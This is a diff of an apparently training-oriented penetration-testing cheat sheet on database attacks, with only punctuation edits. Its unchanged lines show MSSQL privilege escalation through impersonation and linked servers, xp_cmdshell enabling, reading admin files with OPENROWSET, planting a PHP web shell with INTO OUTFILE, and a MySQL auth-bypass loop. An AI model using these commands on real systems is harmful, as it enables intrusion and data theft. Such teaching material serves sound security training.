@@ -24,7 +24,7 @@ You have a database credential from a config file, a spray or SQL injection, and
 
 ## MSSQL
 
-MSSQL is the richest database target on Windows: a single login is often a stepping stone to SYSTEM on the host, to the files on it, and to *other* servers it trusts. Work through it in order — connect, find out who you are, then climb with command execution, impersonation or a linked server.
+MSSQL is the richest database target on Windows: a single login is often a stepping stone to SYSTEM on the host, to the files on it, and to *other* servers it trusts. Work through it in order: connect, find out who you are, then climb with command execution, impersonation or a linked server.
 
 ### Connect
 
@@ -37,7 +37,7 @@ sqlcmd -S TARGET -U user -P pass                        # a Windows box with SSM
 sqlcmd -S . -E                                          # ON the box after RDP: -E uses your own Windows login, no password
 ```
 
-That last line is the step people miss. Once you are *on* a Windows host — say you RDP'd in with a weak account — `sqlcmd -S . -E` (or just `sqlcmd`) opens the local SQL Server as **your current Windows identity with no password** (`-E` is a trusted connection, `.` the local default instance). You are now inside SQL as that low-privileged user, ready to climb. `sqlcmd -Q "SELECT @@version"` runs one query and exits; interactively, type your statements then `GO` on its own line to send the batch.
+That last line is the step people miss. Once you are *on* a Windows host, say you RDP'd in with a weak account, `sqlcmd -S . -E` (or just `sqlcmd`) opens the local SQL Server as **your current Windows identity with no password** (`-E` is a trusted connection, `.` the local default instance). You are now inside SQL as that low-privileged user, ready to climb. `sqlcmd -Q "SELECT @@version"` runs one query and exits; interactively, type your statements then `GO` on its own line to send the batch.
 
 ### Know who you are
 
@@ -69,7 +69,7 @@ EXEC xp_cmdshell 'whoami';
 
 ### Impersonate another login (EXECUTE AS)
 
-SQL Server can let one login *impersonate* another. A sysadmin can impersonate anyone by default; a lesser login can if it was granted `IMPERSONATE` on a target — so this is how you climb from a weak login towards `sa`. Find who you can become, switch to them, do the privileged thing, then `REVERT`:
+SQL Server can let one login *impersonate* another. A sysadmin can impersonate anyone by default; a lesser login can if it was granted `IMPERSONATE` on a target, so this is how you climb from a weak login towards `sa`. Find who you can become, switch to them, do the privileged thing, then `REVERT`:
 
 ```sql
 -- who can I impersonate?
@@ -82,11 +82,11 @@ SELECT SYSTEM_USER, IS_SRVROLEMEMBER('sysadmin');        -- confirm you switched
 REVERT;                                                  -- drop back to your own login when done
 ```
 
-If the login you reach still is not sysadmin, repeat: impersonate someone *they* can impersonate. `EXECUTE AS` chains several hops deep, and each hop inherits the next login's rights — including its linked servers.
+If the login you reach still is not sysadmin, repeat: impersonate someone *they* can impersonate. `EXECUTE AS` chains several hops deep, and each hop inherits the next login's rights, including its linked servers.
 
 ### Linked servers
 
-A linked server is a standing connection one SQL Server holds to another, so you can run queries on the remote box *through* the one you are on. The catch that makes it an attack: the remote query runs as whatever login the link was configured with — frequently `sa` on that remote server. So a link can hand you sysadmin on a machine you never authenticated to. List the links, read through them with `OPENQUERY`, or run a statement with `EXECUTE (...) AT`:
+A linked server is a standing connection one SQL Server holds to another, so you can run queries on the remote box *through* the one you are on. The catch that makes it an attack: the remote query runs as whatever login the link was configured with, frequently `sa` on that remote server. So a link can hand you sysadmin on a machine you never authenticated to. List the links, read through them with `OPENQUERY`, or run a statement with `EXECUTE (...) AT`:
 
 ```sql
 SELECT srvname, isremote FROM sysservers;                -- isremote 0 = a linked (remote) server
@@ -99,7 +99,7 @@ EXECUTE('EXEC sp_configure ''show advanced options'',1; RECONFIGURE; EXEC xp_cmd
 EXECUTE('SELECT * FROM OPENROWSET(BULK N''C:/Users/Administrator/Desktop/flag.txt'', SINGLE_CLOB) AS x') AT [remote.srv];
 ```
 
-Impersonation and linked servers combine, and that combination is the whole Hard assessment: RDP in as a weak user → `sqlcmd -E` as that user → `EXECUTE AS LOGIN = 'john'` (the login that holds the link) → `EXECUTE('... OPENROWSET(BULK ...) ...') AT [local.test.linked.srv]` to read the Administrator's file as the remote's sysadmin login. You never needed a password for `sa` — you borrowed John's link.
+Impersonation and linked servers combine, and that combination is the whole Hard assessment: RDP in as a weak user → `sqlcmd -E` as that user → `EXECUTE AS LOGIN = 'john'` (the login that holds the link) → `EXECUTE('... OPENROWSET(BULK ...) ...') AT [local.test.linked.srv]` to read the Administrator's file as the remote's sysadmin login. You never needed a password for `sa`; you borrowed John's link.
 
 ### Read files and capture hashes
 
@@ -116,7 +116,7 @@ MariaDB is a MySQL fork on the same port and wire protocol, so the `mysql` clien
 
 ```bash
 mysql -h TARGET -u root -p                 # prompts for the password
-mysql -h TARGET -u root -pPassword123      # inline — note there is NO space after -p
+mysql -h TARGET -u root -pPassword123      # inline: note there is NO space after -p
 mariadb -h TARGET -u root -p               # MariaDB's own client, same flags
 mysql -h TARGET -u root -p --skip-ssl      # (or --ssl=FALSE) if the TLS handshake is refused
 ```
@@ -144,8 +144,8 @@ SELECT '<?php system($_GET["c"]); ?>' INTO OUTFILE 'C:\\xampp\\htdocs\\s.php';  
 Client quirks worth knowing:
 
 - `-e "QUERY"` runs one query and exits (`mysql -h TARGET -u root -pPass -e "SHOW DATABASES;"`); interactively, end a statement with `;`, or `\G` for readable vertical output, and `\q` to quit.
-- On a **MariaDB** host you already have a shell on, root usually authenticates through the `unix_socket` plugin, so `sudo mysql` logs in with **no password at all** — a common local privilege escalation when you can run it as root.
-- Old MySQL 5.6.x servers carried an auth-bypass (CVE-2012-2122): retrying the *same* valid-user login a few hundred times could be accepted on a comparison bug — worth a scripted loop against a legacy target.
+- On a **MariaDB** host you already have a shell on, root usually authenticates through the `unix_socket` plugin, so `sudo mysql` logs in with **no password at all**: a common local privilege escalation when you can run it as root.
+- Old MySQL 5.6.x servers carried an auth-bypass (CVE-2012-2122): retrying the *same* valid-user login a few hundred times could be accepted on a comparison bug, worth a scripted loop against a legacy target.
 
 ## Workflow
 
